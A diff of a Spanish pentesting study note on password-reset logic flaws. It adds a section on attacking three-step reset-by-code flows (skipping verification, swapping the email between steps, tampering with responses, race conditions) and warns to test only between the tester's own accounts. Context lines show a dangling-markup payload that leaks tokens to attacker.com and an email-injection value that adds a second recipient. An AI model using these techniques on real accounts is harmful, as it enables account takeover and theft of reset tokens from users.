@@ -4,7 +4,7 @@ tags:
   - Pentesting/Explotacion
   - Authentication
 Descripción: "Forzar el token ataca su valor. Pero aunque el token sea fuerte y haya rate limiting, la lógica del flujo de reset suele estar rota — y un fallo de lógica vale un account…"
-Fecha de actualización: 2026-06-23
+Fecha de actualización: 2026-12-17
 Nota previa: "[[06 - Credenciales por defecto]]"
 Nota siguiente: "[[08 - Bypass de autenticación - acceso directo]]"
 Area: "[[Authentication.base|Authentication]]"
@@ -54,6 +54,32 @@ email=victim@target.com
 - **Fuga del token por `Referer`**: si la página de reset (con el token en la URL) carga recursos de terceros (analytics, CDN), el token se filtra en la cabecera `Referer` hacia esos dominios. Lo recoges de tus logs si controlas alguno.
 - **Dangling markup**: si el `Host` (o un parámetro) se refleja **sin escapar** dentro del HTML del correo de reset, inyectar markup colgante (`'><img src='//attacker.com/?`) hace que el navegador de la víctima filtre el token —y todo lo que siga hasta la próxima comilla— a tu servidor. Más fiable que el `Referer` porque no depende de recursos de terceros.
 - **Inyección de email / segundo destinatario**: si el campo acepta un array o una segunda dirección (`email=victim@target.com&email=attacker@evil.com`, o `email=victim@target.com,attacker@evil.com`), el enlace de reset se envía **también** a ti.
+
+# La máquina de estados: el reset por código
+
+El enlace con token está en retirada; el patrón dominante hoy es el **código de 6 dígitos** que se teclea en la propia web. Cambia el flujo de uno a tres pasos, y <mark style="background: #ADCCFFA6;">cada transición entre pasos es una costura donde el servidor puede estar confiando en el cliente</mark>:
+
+```text
+Paso 1 · POST /forgot    {email}                  → envía el código
+Paso 2 · POST /verify    {email, code}            → responde "ok" y, a veces, un token de paso
+Paso 3 · POST /reset     {email, code, password}  → cambia la contraseña
+```
+
+Las pruebas, en orden de rentabilidad:
+
+| Prueba | El fallo que busca |
+| - | - |
+| **Saltar el paso 2**: ir directo al 3 con un código cualquiera | <mark style="background: #FF5582A6;">Si el paso 3 no revalida el código, el reset se hace sin él</mark> |
+| **Cambiar el `email` entre el paso 2 y el 3** | Verificas con tu cuenta y reseteas la de la víctima: el servidor valida el código contra una identidad y aplica el cambio a otra |
+| **Reutilizar el token de paso** devuelto en el paso 2 contra otra cuenta | El token no está atado al usuario que lo obtuvo |
+| **Manipular la respuesta** del paso 2 (`{"verified":false}` → `true`) | La decisión de avanzar está en el cliente |
+| **Quitar el parámetro `code`** por completo, o enviarlo vacío o como array | Comparación laxa o comprobación ausente (ver [[09 - Bypass de autenticación - modificación de parámetros#Type juggling: cuando la comparación es la vulnerabilidad\|type juggling]]) |
+| **Lanzar 50 códigos simultáneos** con el single-packet attack | Contador de intentos no atómico ([[05 - Bypass de protecciones anti-fuerza-bruta#Race condition: el contador que no es atómico\|race condition]]) |
+
+<mark style="background: #8000E1A6;">La segunda fila es la que más account takeovers produce</mark> y la que menos se prueba, porque requiere dos cuentas y pensar en el flujo como una máquina de estados en vez de como una secuencia de formularios. El patrón vulnerable es siempre el mismo: el servidor guarda "este código es válido" en algún sitio, pero el paso siguiente determina **a quién** aplicar el cambio a partir de un parámetro que llega del cliente.
+
+> [!warning]+ Probar esto toca cuentas reales
+> Un reset consumado **cambia la contraseña** de la cuenta objetivo: no es una lectura, es una escritura irreversible que deja al usuario legítimo fuera. <mark style="background: #FF5582A6;">La prueba se hace siempre entre dos cuentas propias</mark>, y la demostración para el informe termina en el punto en que el servidor acepta el cambio de identidad, no en el cambio consumado contra un tercero. Si el alcance incluye una cuenta de prueba facilitada por el cliente, ese es el objetivo; nunca una cuenta real de un usuario.
 
 # Account takeover en el registro: pre-hijacking
 
